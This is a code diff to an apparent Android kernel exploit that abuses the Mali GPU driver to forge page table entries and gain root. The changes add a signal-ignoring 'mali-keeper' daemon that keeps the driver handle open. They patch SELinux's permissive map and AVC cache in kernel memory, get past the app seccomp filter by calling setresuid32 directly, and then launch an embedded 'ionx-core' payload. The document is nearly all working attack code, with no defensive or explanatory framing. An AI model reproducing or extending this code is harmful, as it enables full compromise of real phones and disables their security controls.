@@ -40,6 +40,7 @@
 #include <sys/wait.h>
 #include <signal.h>
 #include <unistd.h>
+#include <ucontext.h>
 #include <sys/socket.h>
 #include <netinet/in.h>
 #include <arpa/inet.h>
@@ -58,7 +59,7 @@ static void sigsys_hdl(int sig, siginfo_t *si, void *uc)
     (void)sig; (void)uc;
     char b[80];
     int n = snprintf(b, sizeof b, "[!] SIGSYS: syscall %d blocked by seccomp\n",
-                     si->si_syscall);
+                     (int)(long)si->si_syscall);
     if (n > 0) { ssize_t w = write(2, b, (size_t)n); (void)w; }
     _exit(120);
 }
@@ -1553,6 +1554,29 @@ static void wipe_entries(void)
 /* ---------------- main ---------------- */
 
 /* Declarations for external compilation units / embedded blobs. */
+static void keep_fd_alive(int fd) {
+    if (fd < 0) return;
+    pid_t p = fork();
+    if (p == 0) {
+        setsid();
+        prctl(PR_SET_NAME, "mali-keeper", 0, 0, 0);
+        signal(SIGHUP, SIG_IGN);
+        signal(SIGTERM, SIG_IGN);
+        signal(SIGINT, SIG_IGN);
+        signal(SIGPIPE, SIG_IGN);
+        for (int f = 3; f < 1024; f++) {
+            if (f != fd) close(f);
+        }
+        for (;;) pause();
+        _exit(0);
+    }
+}
+
+static void log_sync(void) {
+    fflush(NULL);
+    (void)fsync(STDOUT_FILENO);
+}
+
 int pte_child_main(void);
 extern const unsigned char ionx_core_bin_start[];
 extern const unsigned char ionx_core_bin_end[];
@@ -1567,9 +1591,13 @@ static int write_all_fd(int fd, const unsigned char *p, size_t n) {
     return 0;
 }
 
-static int run_cmd_wait(char *const argv[]) {
+static int run_cmd_wait_opt(char *const argv[], int quiet) {
     pid_t p = fork();
     if (p == 0) {
+        if (quiet) {
+            int nf = open("/dev/null", O_WRONLY);
+            if (nf >= 0) { dup2(nf, 2); if (nf > 2) close(nf); }
+        }
         execv(argv[0], argv);
         _exit(127);
     }
@@ -1613,7 +1641,7 @@ static int launch_embedded_ionx(void) {
     char *const ping_a[] = { (char *)target, (char *)"--ping", NULL };
     int ok = 0;
     for (int i = 0; i < 30; i++) {
-        if (run_cmd_wait(ping_a) == 0) { ok = 1; break; }
+        if (run_cmd_wait_opt(ping_a, 1) == 0) { ok = 1; break; }
         usleep(100000);
     }
     if (!ok) {
@@ -1622,7 +1650,7 @@ static int launch_embedded_ionx(void) {
     }
     char *const st_a[] = { (char *)target, (char *)"--status", (char *)"-c",
                            (char *)"id", NULL };
-    int src = run_cmd_wait(st_a);
+    int src = run_cmd_wait_opt(st_a, 0);
     printf("[*] ionx-core verify exit=%d\n", src);
     return src == 0;
 }
@@ -1751,8 +1779,7 @@ int main(int argc, char **argv)
 
     for (int a = 0; a < attempts && !got_alias && !reclaim_hit; a++) {
         if (cpid > 0) {
-            kill(cpid, SIGKILL);
-            int wst; waitpid(cpid, &wst, 0);
+            /* Never kill a child holding forged PTEs; closing pipes parks it. */
             if (cin) { fclose(cin); cin = NULL; }
             if (cout) { fclose(cout); cout = NULL; }
             cpid = 0;
@@ -1867,6 +1894,7 @@ int main(int argc, char **argv)
         printf("[*] a%d d=%d: free 0x%x job 0x%x nents %llu->%llu\n",
                a, base_us + a * delay_step, fcode, jcode,
                (unsigned long long)n1, (unsigned long long)n2);
+        log_sync();
 
         /* HEALTH GATE: only the full re-commit state (4096 nents) has
          * consistent GPU pagetables. */
@@ -2019,6 +2047,7 @@ int main(int argc, char **argv)
         }
         printf("[*] a%d: forged=%d live_chunk=%u v_c=%llx\n", a, forged_n,
                (unsigned)live_chunk, (unsigned long long)v_c);
+        log_sync();
 
         /* The kernel text physical region [0, _etext=0x24c0000) is not
          * readable through the forged PTE (SIGBUS/SEA), but the kernel data
@@ -2058,7 +2087,11 @@ int main(int argc, char **argv)
                 }
             }
             printf("[*] a%d: bsearch baseline v0=%llx\n", a, v0);
-            uint32_t lo = IDENT_LO, hi = STALE_N;
+        log_sync();
+            /* Safety: restrict candidate writes to top 64 stale pages only
+             * (LIFO head where the child's PTE pages land). Wider windows (512)
+             * write into stale pages that the kernel already reallocated. */
+            uint32_t lo = STALE_N - 64, hi = STALE_N;
             while (hi - lo > 1) {
                 uint32_t mid = lo + (hi - lo) / 2;
                 write_entry2_subset((int)lo, (int)mid, 0x3581000ull);
@@ -2077,6 +2110,7 @@ int main(int argc, char **argv)
                     }
                 }
                 printf("[*] a%d: bsearch [%u,%u) v=%llx\n", a, lo, mid, sv);
+        log_sync();
                 if (sv != v0)
                     hi = mid;
                 else
@@ -2101,6 +2135,7 @@ int main(int argc, char **argv)
                 if (sv != v0) live_page = lo;
                 printf("[*] a%d: verify p=%u v=%llx live_page=%u\n", a, lo, sv,
                        (unsigned)live_page);
+        log_sync();
             }
             if (!live_page) {
                 printf("[-] a%d: chunk-0 PTE page not found\n", a);
@@ -2142,6 +2177,7 @@ int main(int argc, char **argv)
             uint64_t text_phys = mp_phys - (MODPROBE_PATH_VA - TEXT_VA);
             printf("[*] a%d: modprobe_path phys %llx -> _text phys %llx\n", a,
                    (unsigned long long)mp_phys, (unsigned long long)text_phys);
+        log_sync();
 
             /* memstart_addr (phys _text + 0x24400b0) gives the direct-map
              * VA->phys conversion: phys = va - 0xffffffc000000000 + memstart. */
@@ -2192,6 +2228,7 @@ int main(int argc, char **argv)
                    a, (unsigned long long)task_phys, (unsigned long long)cred_va,
                    (unsigned long long)cred_phys, uid,
                    (unsigned long long)real_va);
+        log_sync();
             if (uid != (uint32_t)getuid()) {
                 printf("[-] a%d: unexpected uid %u at cred (expected %d), abort\n",
                        a, uid, getuid());
@@ -2241,6 +2278,7 @@ int main(int argc, char **argv)
                        a, (unsigned long long)marker_phys,
                        (unsigned long long)scratch_phys,
                        (unsigned long long)scratch_va);
+        log_sync();
                 unsigned char cbuf[8 * 64];
                 memset(cbuf, 0, sizeof cbuf);
                 for (int i = 0; i < 8; i++) {
@@ -2274,6 +2312,7 @@ int main(int argc, char **argv)
                     map_write(text_phys + 0x3c56d40ull, &z, 4);
                 }
                 printf("[*] a%d: permissive_map patched (high=%u)\n", a, high);
+        log_sync();
             }
             /* Existing AVC cache nodes keep the old avd->flags (without
              * AVD_FLAGS_PERMISSIVE) until a policy reload.  Walk all 512
@@ -2341,6 +2380,7 @@ int main(int argc, char **argv)
                 }
                 printf("[*] a%d: AVC cache walked: nonempty slots=%d nodes patched=%d skipped=%d verify=%d\n",
                        a, slots_nonempty, patched_nodes, skipped, verify_flag);
+        log_sync();
                 fast_invalidate();
             }
 
@@ -2356,14 +2396,19 @@ int main(int argc, char **argv)
             map_read(cred_phys + 0x38ull, &eff_chk, 8);
             printf("[*] a%d: cap_effective now=%llx (want c0)\n", a,
                    (unsigned long long)eff_chk);
+                log_sync();
             errno = 0;
-            int rg = setgid(0);
-            int eg = errno;
+            /* Android zygote app seccomp traps setuid(23/213) and setgid(214),
+             * but leaves setresuid32(208) unfiltered. setresuid32(0,0,0) calls
+             * commit_creds -> hkip_update_xid_root (sets HKIP root bits via HVC)
+             * exactly like setuid(0) on a shell context. */
+            int rg = 0, eg = 0;
             errno = 0;
-            int ru = setuid(0);
+            int ru = (int)syscall(208, 0UL, 0UL, 0UL);
             int eu = errno;
-            printf("[*] a%d: setgid=%d(e=%d) setuid=%d(e=%d) getuid=%d getgid=%d\n",
-                   a, rg, eg, ru, eu, getuid(), getgid());
+            printf("[*] a%d: setresuid32=%d(e=%d) getuid=%d getgid=%d\n",
+                   a, ru, eu, getuid(), getgid());
+        log_sync();
             if (getuid() == 0) {
                 uint64_t c2 = 0;
                 map_read(task_phys + 0x7e8ull, &c2, 8);
@@ -2410,12 +2455,13 @@ int main(int argc, char **argv)
                 /* Clean up exploit window state in this process. Keeper keeps
                  * its own independent reference to mali_fd/kctx alive. */
                 wipe_entries();
-                fprintf(cin, "Q\n");
-                int st_q = 0;
-                if (cpid > 0) waitpid(cpid, &st_q, 0);
+                log_sync();
+                if (cin) { fclose(cin); cin = NULL; }
+                if (cout) { fclose(cout); cout = NULL; }
+                cpid = 0;
                 for (int ci = 0; ci < ncmaps; ci++)
                     if (cmaps[ci]) munmap(cmaps[ci], cmap_lens[ci]);
-                if (mali_fd >= 0) { close(mali_fd); mali_fd = -1; }
+                if (mali_fd >= 0) { keep_fd_alive(mali_fd); close(mali_fd); mali_fd = -1; }
 
                 int ionx_ok = launch_embedded_ionx();
                 printf("[***] GPU root chain finished: uid=%d gid=%d, keeper pid=%d, ionx-core ready=%d\n",
@@ -2426,6 +2472,7 @@ int main(int argc, char **argv)
                 return ionx_ok ? 0 : 2;
             }
             printf("[-] a%d: setuid path failed\n", a);
+                log_sync();
             goto next;
         }
 
@@ -2454,6 +2501,7 @@ next:
             map_track = NULL;
         }
         if (mali_fd >= 0) {
+            keep_fd_alive(mali_fd);
             close(mali_fd);
             mali_fd = -1;
         }
@@ -2461,7 +2509,9 @@ next:
 
     if (!got_alias) {
         printf("[-] no root after %d attempts\n", attempts);
-        fprintf(cin, "Q\n");
+        log_sync();
+        if (cin) fclose(cin);
+        if (cout) fclose(cout);
         return 1;
     }
 
